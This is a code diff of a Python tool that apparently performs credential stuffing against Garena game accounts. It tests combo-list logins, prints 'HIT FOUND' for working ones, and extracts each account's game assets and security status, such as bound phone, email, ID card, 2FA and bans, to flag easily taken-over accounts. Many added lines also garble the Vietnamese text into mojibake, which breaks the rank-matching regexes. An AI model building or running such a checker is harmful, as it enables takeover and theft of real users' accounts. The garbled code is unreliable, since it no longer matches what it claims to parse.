@@ -2853,7 +2808,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     break
             result["country"] = _resolved
 
-            # ── Liên Quân (AOV) skin check ──
+            # â”€â”€ LiĂªn QuĂ¢n (AOV) skin check â”€â”€
             if aov_token:
                 skins = _hr.get('skins')
                 if skins:
@@ -2864,43 +2819,19 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                 weekly = _hr.get('weekly') or {}
                 if weekly:
                     result['aov_name'] = weekly.get('name', '')
-                    rank_base  = weekly.get('rank', '')
-                    rank_stars = int(weekly.get('rank_stars') or 0)
-                    result['aov_rank_id']    = weekly.get('rank_id')
-                    result['aov_rank_stars'] = rank_stars
-                    result['aov_rank_entry'] = weekly.get('rank_entry', {})
-                    if rank_stars and rank_base:
-                        r_low = rank_base.lower()
-                        if 'cao th' in r_low or 'master' in r_low:
-                            result['aov_rank'] = f"{rank_base} {rank_stars}"
-                        else:
-                            result['aov_rank'] = rank_base
-                    else:
-                        result['aov_rank'] = rank_base
+                    result['aov_rank_id'] = weekly.get('rank_id')
+                    rank_base = (weekly.get('rank') or '').strip()
+                    if rank_base:
+                        # KhĂ´ng giá»¯/hiá»ƒn thá»‹ sá»‘ sao náº¿u API nhĂºng sá»‘ á»Ÿ cuá»‘i rank.
+                        result['aov_rank'] = re.sub(r'\s*\d+$', '', rank_base).strip()
 
                 if kt:
                     result['aov_level']    = kt.get('level', 0)
                     result['aov_reg_time'] = kt.get('register_time', '')
                     result['aov_banned']   = 'YES' if _is_yes(kt.get('banned', 'NO')) else 'NO'
-                    kt_stars = int(kt.get('rank_stars') or 0)
-                    kt_rank  = kt.get('rank')
-                    if kt_stars > 0:
-                        result['aov_rank_stars'] = kt_stars
-                        r_base = result.get('aov_rank') or kt_rank or 'Cao Thủ'
-                        r_base = re.sub(r'\s*\d+$', '', r_base)
-                        r_low  = r_base.lower()
-                        if 'cao th' in r_low or 'master' in r_low:
-                            result['aov_rank'] = f"{r_base} {kt_stars}"
-                        else:
-                            result['aov_rank'] = r_base
-                    elif not result.get('aov_rank') and kt_rank:
-                        rank_base = kt_rank
-                        r_low = rank_base.lower()
-                        result['aov_rank_stars'] = kt_stars
-                        if kt_stars and ('cao th' in r_low or 'master' in r_low):
-                            result['aov_rank'] = f"{rank_base} {kt_stars}"
-                        else:
-                            result['aov_rank'] = rank_base
+                    kt_rank = (kt.get('rank') or '').strip()
+                    if not result.get('aov_rank') and kt_rank:
+                        result['aov_rank'] = re.sub(r'\s*\d+$', '', kt_rank).strip()
                         result['aov_rank_source'] = 'kientuong'
                     result['_kt_player'] = kt.get('_raw_player', {})
 
@@ -2912,13 +2843,13 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                 except Exception:
                     pass
 
-            # ── RoV TH skin check (same sale engine, TCP ROV token) ──
+            # â”€â”€ RoV TH skin check (same sale engine, TCP ROV token) â”€â”€
             if rov_token:
                 rov_skins = _hr.get('rov_skins') or {}
                 if rov_skins and (rov_skins.get('total_skins') or rov_skins.get('cp')):
                     result['rov_skins'] = rov_skins
 
-            # ── RoV Thailand merge from termgame.com flow ──
+            # â”€â”€ RoV Thailand merge from termgame.com flow â”€â”€
             rov_th = _hr.get('rov_th') or {}
             if rov_th:
                 result['rov_th'] = rov_th
@@ -2984,7 +2915,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     result["fcmobile_rankDGL"]  = fm.get("rankDGL")
                     result["fcmobile_point"]    = fm.get("point")
 
-            # ── Delta Force merge ──
+            # â”€â”€ Delta Force merge â”€â”€
             df = _hr.get('df') or {}
             if df:
                 result['delta_force'] = df
@@ -2998,15 +2929,9 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     result['df_uid_game'] = df.get('df_uid_game', '')
 
         if result.get("aov_rank"):
-            # Lọc số sao cũ dính liền nếu có để dịch cho chuẩn
+            # Chá»‰ giá»¯ tĂªn rank, bá» sá»‘ sao.
             base_r = re.sub(r'\s*\d+$', '', result["aov_rank"]).strip()
-            trans_r = _translate_aov_rank(base_r)
-            # Thêm lại số sao nếu có
-            stars = result.get("aov_rank_stars", 0)
-            if stars > 0 and trans_r in ("Cao Thủ", "Chiến Tướng"):
-                result["aov_rank"] = f"{trans_r} {stars}"
-            else:
-                result["aov_rank"] = trans_r
+            result["aov_rank"] = _translate_aov_rank(base_r)
 
         return result
 
@@ -3035,17 +2960,17 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
         if conn_slot_acquired:
             _conn_sem.release()  # tra lai slot cho thread khac
 
-# ── Pretty printer ────────────────────────────────────────────────────────────
+# â”€â”€ Pretty printer â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _print_hit_box(r: dict):
     """Print a highlighted HIT box in the CMD with all key info."""
     sk = r.get('aov_skins') or {}
-    sep = _c(C.CYAN, '─' * 62)
-    top = _c(C.BG_GREEN + C.BOLD + C.WHITE, '  ✔  HIT FOUND  ✔  '.center(62))
+    sep = _c(C.CYAN, 'â”€' * 62)
+    top = _c(C.BG_GREEN + C.BOLD + C.WHITE, '  âœ”  HIT FOUND  âœ”  '.center(62))
     print(f"\n{top}")
     print(sep)
 
     def row(label: str, value: str, color: str = C.WHITE):
-        lbl = _c(C.YELLOW, f"  ► {label:<18}")
+        lbl = _c(C.YELLOW, f"  â–º {label:<18}")
         val = _c(color, value)
         print(f"{lbl}{val}")
 
@@ -3088,11 +3013,11 @@ def _print_hit_box(r: dict):
     auth_str = _c(C.GREEN, 'YES') if (r.get('authenticator_enable') or r.get('two_step_verify')) else _c(C.RED, 'NO')
     ban_raw  = r.get('aov_banned', 'NO')
     ban_str  = _c(C.RED, 'BAN') if _is_yes(ban_raw) else _c(C.GREEN, 'OK')
-    print(f"  {_c(C.YELLOW, '► Security          ')}SĐT:{mob_str}  Mail:{mail_str}  FB:{fb_str}  CCCD:{cccd_str}  2FA:{auth_str}  BAN:{ban_str}")
+    print(f"  {_c(C.YELLOW, 'â–º Security          ')}SÄT:{mob_str}  Mail:{mail_str}  FB:{fb_str}  CCCD:{cccd_str}  2FA:{auth_str}  BAN:{ban_str}")
 
     shells = r.get('shells', 0)
     if shells:
-        row("Sò",       str(shells), C.YELLOW)
+        row("SĂ²",       str(shells), C.YELLOW)
     _sess_ip  = (r.get('last_session_ip') or '').strip()
     _sess_cc  = (r.get('last_session_country') or '').strip()
     _sess_dt  = (r.get('last_session_time') or '').strip()
@@ -3108,12 +3033,11 @@ def _print_hit_box(r: dict):
     if aov_server:
         row("Server", aov_server, C.CYAN)
     if aov_rank:
-        stars = int(r.get('aov_rank_stars') or 0) or _extract_master_stars(aov_rank)
-        row("Rank", _rank_display(aov_rank, stars), C.MAGENTA)
+        row("Rank", _format_rank(aov_rank), C.MAGENTA)
     if aov_lv:
         row("Level",    str(aov_lv))
     if aov_reg:
-        row("Ngày đăng ký", aov_reg)
+        row("NgĂ y Ä‘Äƒng kĂ½", aov_reg)
     # Ban details
     ban_raw = r.get('aov_banned', 'NO')
     if _is_yes(ban_raw):
@@ -3124,12 +3048,12 @@ def _print_hit_box(r: dict):
             try:
                 import datetime as _dt2
                 unban_str = _dt2.datetime.fromtimestamp(int(unban_ts)).strftime('%d/%m/%Y %H:%M')
-                row("BAN đến", unban_str, C.RED)
+                row("BAN Ä‘áº¿n", unban_str, C.RED)
             except Exception:
                 pass
         ban_reason = (ban_info.get('reason') or '').strip()
         if ban_reason:
-            row("Lý do BAN", ban_reason, C.RED)
+            row("LĂ½ do BAN", ban_reason, C.RED)
     # Sale item history
     item_history = r.get('aov_item_history') or []
     if item_history:
@@ -3140,7 +3064,7 @@ def _print_hit_box(r: dict):
             extra = (it.get('extra') or it.get('source') or '?')[:20]
             cost = it.get('costStr') or ''
             hist_parts.append(f"{ts} {extra}({cost})" if cost else f"{ts} {extra}")
-        row("Lịch sử mua", ' | '.join(hist_parts), C.GRAY)
+        row("Lá»‹ch sá»­ mua", ' | '.join(hist_parts), C.GRAY)
 
     total_sk   = sk.get('total_skins', 0)
     total_chmp = sk.get('total_champs', 0)
@@ -3154,7 +3078,7 @@ def _print_hit_box(r: dict):
             names = ', '.join(sk.get(f'{tier}_list', [])[:5])
             row(f"{label}({cnt})",  names, C.CYAN)
 
-    # ── RoV Thailand ──
+    # â”€â”€ RoV Thailand â”€â”€
     rov_name   = (r.get('rov_name') or '').strip()
     rov_server = (r.get('rov_server') or '').strip()
     rov_sk     = r.get('rov_skins') or {}
@@ -3178,7 +3102,7 @@ def _print_hit_box(r: dict):
                     names = ', '.join(rov_sk.get(f'{tier}_list', [])[:4])
                     row(f"RoV {lbl}({cnt})", names, C.CYAN)
 
-    # ── Delta Force ──
+    # â”€â”€ Delta Force â”€â”€
     df_name  = (r.get('df_nickname') or '').strip()
     df_rank  = (r.get('df_rank') or '').strip()
     df_level = r.get('df_level', 0)
@@ -3202,20 +3126,20 @@ def _print_hit_box(r: dict):
         if df_err:
             row("Delta Force", f"[{df_err}]", C.GRAY)
 
-    # ── Security signals ──
+    # â”€â”€ Security signals â”€â”€
     suspicious = int(r.get('suspicious', 0) or 0)
     if suspicious:
         row("!! Suspicious", str(suspicious), C.RED)
     garena_created = r.get('garena_created', '')
     if garena_created:
-        row("Tạo GR",   garena_created)
+        row("Táº¡o GR",   garena_created)
     ll = r.get('last_login', '')
     if ll:
-        row("Đăng nhập", _fmt_last_login(ll), C.YELLOW)
+        row("ÄÄƒng nháº­p", _fmt_last_login(ll), C.YELLOW)
 
     tinh_trang = _derive_tinh_trang(r)
-    tt_color   = C.GREEN if tinh_trang == 'Acc Trắng' else (C.RED if 'Full' in tinh_trang or 'fetch fail' in tinh_trang else C.YELLOW)
-    row("Tình Trạng", tinh_trang, tt_color)
+    tt_color   = C.GREEN if tinh_trang == 'Acc Tráº¯ng' else (C.RED if 'Full' in tinh_trang or 'fetch fail' in tinh_trang else C.YELLOW)
+    row("TĂ¬nh Tráº¡ng", tinh_trang, tt_color)
 
     print(sep + "\n")
 
@@ -3244,15 +3168,15 @@ def _print_result(r: dict, verbose: bool = False, stats: dict = None):
         if verbose and r.get('session_key'):
             print(_c(C.GRAY, f"  SessKey: {r['session_key']}"))
     elif status == "INVALID":
-        print(_c(C.RED, f"\n ✘ [DIE]") + _c(C.GRAY, f" {acc}:{pw}") + stat_str)
+        print(_c(C.RED, f"\n âœ˜ [DIE]") + _c(C.GRAY, f" {acc}:{pw}") + stat_str)
     elif status == "TIMEOUT":
-        print(_c(C.YELLOW, f"\n ⏱ [TIMEOUT]") + _c(C.GRAY, f" {acc}") + stat_str)
+        print(_c(C.YELLOW, f"\n â± [TIMEOUT]") + _c(C.GRAY, f" {acc}") + stat_str)
     elif status == "MISS":
-        # Lọc bỏ MISS result=101/105/174 (tài khoản không phải Garena) — không in
+        # Lá»c bá» MISS result=101/105/174 (tĂ i khoáº£n khĂ´ng pháº£i Garena) â€” khĂ´ng in
         detail = r.get('detail', '')
         skip_codes = ('result=101', 'result=105', 'result=174')
         if any(c in detail for c in skip_codes):
-            return  # im lặng, không in
+            return  # im láº·ng, khĂ´ng in
         print(_c(C.GRAY, f"\n ! [MISS]") + _c(C.GRAY, f" {acc} {detail}") + stat_str)
     else:
         detail = r.get('detail', '')
@@ -3277,32 +3201,32 @@ def _print_bulk_status(stats: dict, started_at: float):
     sys.stdout.write(f"\r\033[K{line}")
     sys.stdout.flush()
 
-# ── Helpers ────────────────────────────────────────────────────────────────────
+# â”€â”€ Helpers â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _fmt_last_login(ts_str: str) -> str:
-    """Format last login as relative date like 'Hôm Nay (HH:MM:SS dd/mm/yyyy)'."""
+    """Format last login as relative date like 'HĂ´m Nay (HH:MM:SS dd/mm/yyyy)'."""
     if not ts_str:
         return 'N/A'
     import datetime as _dt
     try:
         dt = _dt.datetime.strptime(ts_str, '%Y-%m-%d %H:%M:%S')
         if dt.year < 2010:
-            return 'Chưa từng đăng nhập'
+            return 'ChÆ°a tá»«ng Ä‘Äƒng nháº­p'
             
         now = _dt.datetime.now()
         delta = (now.date() - dt.date()).days
         time_part = dt.strftime('%H:%M:%S %d/%m/%Y')
         if delta == 0:
-            return f'Hôm Nay ({time_part})'
+            return f'HĂ´m Nay ({time_part})'
         elif delta == 1:
-            return f'Hôm Qua ({time_part})'
+            return f'HĂ´m Qua ({time_part})'
         elif delta <= 7:
-            return f'{delta} ngày trước ({time_part})'
+            return f'{delta} ngĂ y trÆ°á»›c ({time_part})'
         elif delta <= 30:
-            return f'{delta // 7} tuần trước ({time_part})'
+            return f'{delta // 7} tuáº§n trÆ°á»›c ({time_part})'
         elif delta <= 365:
-            return f'{delta // 30} tháng trước ({time_part})'
+            return f'{delta // 30} thĂ¡ng trÆ°á»›c ({time_part})'
         else:
-            return f'{delta // 365} năm trước ({time_part})'
+            return f'{delta // 365} nÄƒm trÆ°á»›c ({time_part})'
     except Exception:
         return ts_str
 
@@ -3321,11 +3245,11 @@ def _derive_tinh_trang(h: dict) -> str:
     email_verified = h.get('email_verified', False)
     masked_email = h.get('masked_email', '')
     has_email = email_verified or email_v > 0
-    # Nếu có masked_email và không phải toàn dấu *
+    # Náº¿u cĂ³ masked_email vĂ  khĂ´ng pháº£i toĂ n dáº¥u *
     if masked_email and masked_email.replace('*', '').replace('@', '').replace('.', ''):
         has_email = True
     
-    # SĐT
+    # SÄT
     mobile_bound = h.get('mobile_bound', False)
     masked_phone = h.get('masked_phone', '')
     prefill_phone = (h.get('aov_prefill_mobile') or '').strip() or \
@@ -3337,7 +3261,7 @@ def _derive_tinh_trang(h: dict) -> str:
     auth = h.get('authenticator_enable', 0) or h.get('two_step_verify', 0)
     
     parts = []
-    if has_phone:   parts.append('SĐT')
+    if has_phone:   parts.append('SÄT')
     if has_email:   parts.append('Mail')
     if fb:          parts.append('FB')
     if cccd:        parts.append('CCCD')
@@ -3351,11 +3275,11 @@ def _derive_tinh_trang(h: dict) -> str:
 
     total = len(parts)
     if total == 0:
-        base = 'Acc Trắng'
+        base = 'Acc Tráº¯ng'
     elif total >= 4:
         base = 'Full Info'
     else:
-        base = 'Acc Dính ' + ' + '.join(parts)
+        base = 'Acc DĂ­nh ' + ' + '.join(parts)
 
     suffix = []
     if is_banned:
@@ -3372,7 +3296,7 @@ def _normalize_country(code: str) -> str:
     code = str(code).strip().upper()
     mapping = {
         "AF": "AFGHANISTAN",
-        "AX": "ÅLAND ISLANDS",
+        "AX": "Ă…LAND ISLANDS",
         "AL": "ALBANIA",
         "DZ": "ALGERIA",
         "AS": "AMERICAN SAMOA",
@@ -3427,7 +3351,7 @@ def _normalize_country(code: str) -> str:
         "CR": "COSTA RICA",
         "HR": "CROATIA",
         "CU": "CUBA",
-        "CW": "CURAÇAO",
+        "CW": "CURAĂ‡AO",
         "CY": "CYPRUS",
         "CZ": "CZECH REPUBLIC",
         "DK": "DENMARK",
@@ -3548,11 +3472,11 @@ def _normalize_country(code: str) -> str:
         "PT": "PORTUGAL",
         "PR": "PUERTO RICO",
         "QA": "QATAR",
-        "RE": "RÉUNION",
+        "RE": "RĂ‰UNION",
         "RO": "ROMANIA",
         "RU": "RUSSIAN FEDERATION",
         "RW": "RWANDA",
-        "BL": "SAINT BARTHÉLEMY",
+        "BL": "SAINT BARTHĂ‰LEMY",
         "SH": "SAINT HELENA, ASCENSION AND TRISTAN DA CUNHA",
         "KN": "SAINT KITTS AND NEVIS",
         "LC": "SAINT LUCIA",
@@ -3642,89 +3566,44 @@ def _format_rank(rank: str) -> str:
         t = re.sub(pattern, "", src).strip()
         t = re.sub(r"\s+", " ", t).strip()
         return t.upper()
-    if "kim cương" in low or "kim cuong" in low or re.search(r"\bk\s*\.\s*c(?:uong|ương)\b", low):
-        return ("K.Cương " + _tail(low, r"kim\s*c(?:uong|ương)|k\s*\.\s*c(?:uong|ương)")).strip()
+    if "kim cÆ°Æ¡ng" in low or "kim cuong" in low or re.search(r"\bk\s*\.\s*c(?:uong|Æ°Æ¡ng)\b", low):
+        return ("K.CÆ°Æ¡ng " + _tail(low, r"kim\s*c(?:uong|Æ°Æ¡ng)|k\s*\.\s*c(?:uong|Æ°Æ¡ng)")).strip()
     if "tinh anh" in low or "tinh_anh" in low or "tinh-anh" in low or "tinhanh" in low or re.search(r"\bt\s*\.\s*anh\b", low):
         return ("T.Anh " + _tail(low, r"tinh\s*anh|tinh_anh|tinh-anh|tinhanh|t\s*\.\s*anh")).strip()
-    if "cao thủ" in low or "cao thu" in low:
-        return ("Cao Thủ " + _tail(low, r"cao\s*thủ|cao\s*thu")).strip()
-    if "thách đấu" in low or "thach dau" in low:
-        return ("Thách Đấu " + _tail(low, r"thách\s*đấu|thach\s*dau")).strip()
-    if "chiến tướng" in low or "chien tuong" in low:
-        return ("Chiến Tướng " + _tail(low, r"chiến\s*tướng|chien\s*tuong")).strip()
-    if "bạch kim" in low or "bach kim" in low:
-        return ("B.Kim " + _tail(low, r"bạch\s*kim|bach\s*kim")).strip()
-    if "bac" in low or "bạc" in low:
-        return ("Bạc " + _tail(low, r"bạc|bac")).strip()
-    if "vàng" in low or "vang" in low:
-        return ("Vàng " + _tail(low, r"vàng|vang")).strip()
-    if "đồng" in low or "dong" in low:
-        return ("Đồng " + _tail(low, r"đồng|dong")).strip()
+    if "cao thá»§" in low or "cao thu" in low:
+        return ("Cao Thá»§ " + _tail(low, r"cao\s*thá»§|cao\s*thu")).strip()
+    if "thĂ¡ch Ä‘áº¥u" in low or "thach dau" in low:
+        return ("ThĂ¡ch Äáº¥u " + _tail(low, r"thĂ¡ch\s*Ä‘áº¥u|thach\s*dau")).strip()
+    if "chiáº¿n tÆ°á»›ng" in low or "chien tuong" in low:
+        return ("Chiáº¿n TÆ°á»›ng " + _tail(low, r"chiáº¿n\s*tÆ°á»›ng|chien\s*tuong")).strip()
+    if "báº¡ch kim" in low or "bach kim" in low:
+        return ("B.Kim " + _tail(low, r"báº¡ch\s*kim|bach\s*kim")).strip()
+    if "bac" in low or "báº¡c" in low:
+        return ("Báº¡c " + _tail(low, r"báº¡c|bac")).strip()
+    if "vĂ ng" in low or "vang" in low:
+        return ("VĂ ng " + _tail(low, r"vĂ ng|vang")).strip()
+    if "Ä‘á»“ng" in low or "dong" in low:
+        return ("Äá»“ng " + _tail(low, r"Ä‘á»“ng|dong")).strip()
     return s
 
-def _rank_display(rank: str, stars: int = 0) -> str:
-    """Format rank string with ★ symbols. Used in both hit box and hit.txt."""
-    if not rank:
-        return rank
-    disp = _format_rank(rank)
-    if stars:
-        low_r = disp.lower()
-        if 'cao th' in low_r or 'chiến tướng' in low_r or 'chien tuong' in low_r:
-            return f"{disp} (★{stars})"
-        return f"{disp} {'★' * min(stars, 5)}"
-    _div_map = [(' IV', ' ★★★★'), (' III', ' ★★★'), (' II', ' ★★'), (' I', ' ★')]
-    disp_up = disp.upper()
-    for roman, sym in _div_map:
-        if disp_up.endswith(roman):
-            return disp[:-len(roman)] + sym
-    return disp
-
-
-def _extract_master_stars(rank_raw: str) -> int:
-    """Lấy số sao Cao Thủ từ chuỗi rank. Trả về 1-50 nếu là Cao Thủ, 0 nếu không xác định.
-    Cao Thủ trong AOV có tới 50 sao trước khi lên Chiến Tướng.
-    Hỗ trợ: 'Cao Thủ 6', 'cao thu 12', 'Master 50', 'cao_thu_25', v.v.
-    """
-    if not rank_raw:
-        return 0
-    s = str(rank_raw).strip().lower()
-    s = unicodedata.normalize("NFKD", s).encode("ascii", "ignore").decode("ascii")
-    s = re.sub(r"[_\-]+", " ", s)
-    # Chỉ áp dụng với Cao Thủ (master)
-    if not re.search(r"cao\s*thu|\bmaster\b", s):
-        return 0
-    # Tìm số liền sau tên rank (1-50)
-    m = re.search(r"(?:cao\s*thu|master)\s*(\d{1,2})", s)
-    if m:
-        n = int(m.group(1))
-        if 1 <= n <= 50:
-            return n
-    # Tìm số bất kỳ trong chuỗi (1-50)
-    m2 = re.search(r"\b(\d{1,2})\b", s)
-    if m2:
-        n = int(m2.group(1))
-        if 1 <= n <= 50:
-            return n
-    return 0
-
-# ── Bulk loader ───────────────────────────────────────────────────────────────
+# â”€â”€ Bulk loader â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _format_hit_line(h: dict) -> str:
     """Format a HIT result in old aov.txt style with new fields appended."""
     sk = h.get('aov_skins', {})
 
-    # ── Email ──
+    # â”€â”€ Email â”€â”€
     masked_email = h.get('masked_email', '')
     email_v = h.get('email_v', 0)
     has_masked_email = bool(masked_email and masked_email.replace('*', '').replace('@', '').replace('.', ''))
     if has_masked_email:
         ok = bool(h.get('email_verified')) or bool(int(email_v or 0))
-        email_str = f"Yes [{masked_email}] ({'ĐÃ XÁC THỰC' if ok else 'CHƯA XÁC THỰC'})"
+        email_str = f"Yes [{masked_email}] ({'ÄĂƒ XĂC THá»°C' if ok else 'CHÆ¯A XĂC THá»°C'})"
     elif h.get('email_verified'):
-        email_str = 'Yes [ĐÃ XÁC THỰC]'
+        email_str = 'Yes [ÄĂƒ XĂC THá»°C]'
     else:
         email_str = 'No'
 
-    # ── SĐT ──
+    # â”€â”€ SÄT â”€â”€
     # Uu tien so day du tu prefill, fallback sang masked_phone
     _prefill_phone = (h.get('aov_prefill_mobile') or '').strip() or \
                      (h.get('fcmobile_prefill_mobile') or '').strip()
@@ -3737,25 +3616,25 @@ def _format_hit_line(h: dict) -> str:
     else:
         sdt_str = 'No'
 
-    # ── Pass ──
+    # â”€â”€ Pass â”€â”€
     pass_str = 'Yes' if h.get('password_set') else 'No'
 
-    # ── FB ──
+    # â”€â”€ FB â”€â”€
     _fb_uid_f = (h.get('fb_uid') or '').strip()
     fb_str = f'YES [{_fb_uid_f}]' if h.get('fb_linked') and _fb_uid_f else ('YES' if h.get('fb_linked') else 'NO')
 
-    # ── Ban ──
+    # â”€â”€ Ban â”€â”€
     ban_raw = h.get('aov_banned', 'NO')
     ban_str = 'YES' if _is_yes(ban_raw) else 'NO'
 
-    # ── CCCD (new) ──
+    # â”€â”€ CCCD (new) â”€â”€
     idcard = h.get('idcard', '')
     if idcard and idcard.replace('*', ''):
         cccd_str = f'Yes [{idcard}]'
     else:
         cccd_str = 'No'
 
-    # ── Authen (new) ──
+    # â”€â”€ Authen (new) â”€â”€
     auth_en = h.get('authenticator_enable', 0)
     two_step = h.get('two_step_verify', 0)
     if auth_en:
@@ -3778,20 +3657,20 @@ def _format_hit_line(h: dict) -> str:
     ctry = (h.get("country") or "").strip()
     if ctry:
         parts.append(f"Country={ctry}")
-    parts.append(f"Sò={h.get('shells', 0)}")
+    parts.append(f"SĂ²={h.get('shells', 0)}")
     parts.append(f"Email={email_str}")
-    parts.append(f"SĐT={sdt_str}")
+    parts.append(f"SÄT={sdt_str}")
     parts.append(f"Pass={pass_str}")
     parts.append(f"FB={fb_str}")
     parts.append(f"BAN={ban_str}")
 
     ll = h.get('last_login', '')
     if ll:
-        parts.append(f"Đ.nhập={ll}")
+        parts.append(f"Ä.nháº­p={ll}")
 
     gc = h.get('garena_created', '')
     if gc:
-        parts.append(f"Tạo GR={gc}")
+        parts.append(f"Táº¡o GR={gc}")
 
     fb_lt = h.get('fb_link_time', '')
     if fb_lt:
@@ -3812,8 +3691,7 @@ def _format_hit_line(h: dict) -> str:
         parts.append(f"Server={aov_server}")
 
     aov_rank = h.get('aov_rank', '')
-    _rank_stars = int(h.get('aov_rank_stars') or 0) or _extract_master_stars(aov_rank)
-    parts.append(f"Rank={_rank_display(aov_rank, _rank_stars) if aov_rank else 'Chưa có'}")
+    parts.append(f"Rank={_format_rank(aov_rank) if aov_rank else 'ChÆ°a cĂ³'}")
 
     aov_lv = h.get('aov_level', 0)
     if aov_lv:
@@ -3821,20 +3699,20 @@ def _format_hit_line(h: dict) -> str:
 
     aov_reg = h.get('aov_reg_time', '')
     if aov_reg:
-        parts.append(f"Ngày ĐK={aov_reg}")
+        parts.append(f"NgĂ y ÄK={aov_reg}")
 
     parts.append(f"Skin={sk.get('total_skins', 0)}")
-    parts.append(f"Tướng={sk.get('total_champs', 0)}")
+    parts.append(f"TÆ°á»›ng={sk.get('total_champs', 0)}")
     parts.append(f"QH={sk.get('cp', 0)}")
 
-    # ── New fields ──
+    # â”€â”€ New fields â”€â”€
     parts.append(f"CCCD={cccd_str}")
     parts.append(f"Authen={authen_str}")
     aov_prefill = (h.get("aov_prefill_mobile") or "").strip()
     if aov_prefill and "*" not in aov_prefill:
         parts.append(f"LQ_SDT={aov_prefill}")
 
-    # ── RoV TH ──
+    # â”€â”€ RoV TH â”€â”€
     rov_name_h = (h.get('rov_name') or '').strip()
     if rov_name_h:
         parts.append(f"RoV={rov_name_h}")
@@ -3850,7 +3728,7 @@ def _format_hit_line(h: dict) -> str:
             if cnt:
                 parts.append(f"RoV_{lbl}({cnt})={', '.join(rov_sk_h.get(f'{tier}_list',[]))}")
 
-    # ── Skin tiers (only when > 0) ──
+    # â”€â”€ Skin tiers (only when > 0) â”€â”€
     ss_cnt = sk.get('ss', 0)
     if ss_cnt:
         parts.append(f"SS({ss_cnt})={', '.join(sk.get('ss_list', []))}")
@@ -3864,7 +3742,7 @@ def _format_hit_line(h: dict) -> str:
     if other_cnt:
         parts.append(f"Other({other_cnt})={', '.join(sk.get('other_list', []))}")
 
-    # ── Delta Force ──
+    # â”€â”€ Delta Force â”€â”€
     df_nick = (h.get('df_nickname') or '').strip()
     if df_nick:
         parts.append(f"DF={df_nick}")
@@ -3878,7 +3756,7 @@ def _format_hit_line(h: dict) -> str:
         if df_mt:
             parts.append(f"DF_Match={df_mt}")
 
-    # ── Security signals ──
+    # â”€â”€ Security signals â”€â”€
     if int(h.get('suspicious', 0) or 0):
         parts.append(f"Suspicious={h['suspicious']}")
     if h.get('init_ip'):
@@ -3892,8 +3770,8 @@ def _format_hit_line(h: dict) -> str:
         _s0 = _sops[0]
         parts.append(f"SecOp={_s0.get('type','')} {_s0.get('time','')} {_s0.get('ip','')}".strip())
 
-    # ── Tình Trạng ──
-    parts.append(f"Tình Trạng={_derive_tinh_trang(h)}")
+    # â”€â”€ TĂ¬nh Tráº¡ng â”€â”€
+    parts.append(f"TĂ¬nh Tráº¡ng={_derive_tinh_trang(h)}")
 
     return ' | '.join(parts)
 
@@ -3918,13 +3796,13 @@ def _format_fc_line(h: dict) -> str:
     mail_ok = bool(h.get("email_verified")) or bool(int(h.get("email_v", 0) or 0))
     masked_email = (h.get("masked_email") or "").strip()
     if masked_email:
-        mail_str = f"{masked_email} ({'ĐÃ XÁC THỰC' if mail_ok else 'CHƯA XÁC THỰC'})"
+        mail_str = f"{masked_email} ({'ÄĂƒ XĂC THá»°C' if mail_ok else 'CHÆ¯A XĂC THá»°C'})"
     else:
         mail_str = "YES" if mail_ok else "NO"
     sdt_str = "YES" if bool(h.get("mobile_bound")) else "NO"
-    sdt_extra = " (Đổi được)" if sdt_str == "YES" and not (h.get("masked_phone") or "").strip() else ""
+    sdt_extra = " (Äá»•i Ä‘Æ°á»£c)" if sdt_str == "YES" and not (h.get("masked_phone") or "").strip() else ""
     auth_on = bool(int(h.get("authenticator_enable", 0) or 0)) or bool(int(h.get("two_step_verify", 0) or 0))
-    auth_str = "BẬT" if auth_on else "TẮT"
+    auth_str = "Báº¬T" if auth_on else "Táº®T"
 
     last_topup = h.get("topup_time", 0) or 0
     prefill_mobile = (h.get("fcmobile_prefill_mobile") or "").strip()
@@ -3932,8 +3810,8 @@ def _format_fc_line(h: dict) -> str:
         f"{acc}|{pw}||"
         f"LV: {lv}|OVR: {ovr}|ROLE: {role}|POINT: {point}|BALANCE: {bal}|"
         f"RANK_TCN: {r_tcn}|RANK_DDC: {r_ddc}|RANK_DGL: {r_dgl}|TOKEN: {token}|"
-        f"Fb: {fb_str}|CMND: {cmnd_str}|Mail:{mail_str}|SĐT: {sdt_str}{sdt_extra}|"
-        f"LS NẠP:{last_topup}|TTAUTHEN:{auth_str}|FC_SDT: {prefill_mobile}"
+        f"Fb: {fb_str}|CMND: {cmnd_str}|Mail:{mail_str}|SÄT: {sdt_str}{sdt_extra}|"
+        f"LS Náº P:{last_topup}|TTAUTHEN:{auth_str}|FC_SDT: {prefill_mobile}"
     )
 
 def load_combos(filepath: str):
@@ -3967,7 +3845,7 @@ def _save_result(r: dict):
     acc_pw = f"{r['account']}:{r['password']}"
     status = r.get("status", "")
 
-    # Bẻ lái toàn bộ logic lưu của nước ngoài để không bị trộn lẫn vào Việt Nam
+    # Báº» lĂ¡i toĂ n bá»™ logic lÆ°u cá»§a nÆ°á»›c ngoĂ i Ä‘á»ƒ khĂ´ng bá»‹ trá»™n láº«n vĂ o Viá»‡t Nam
     is_foreign_aov = bool(r.get('is_th_rov') or r.get('is_tw_aov'))
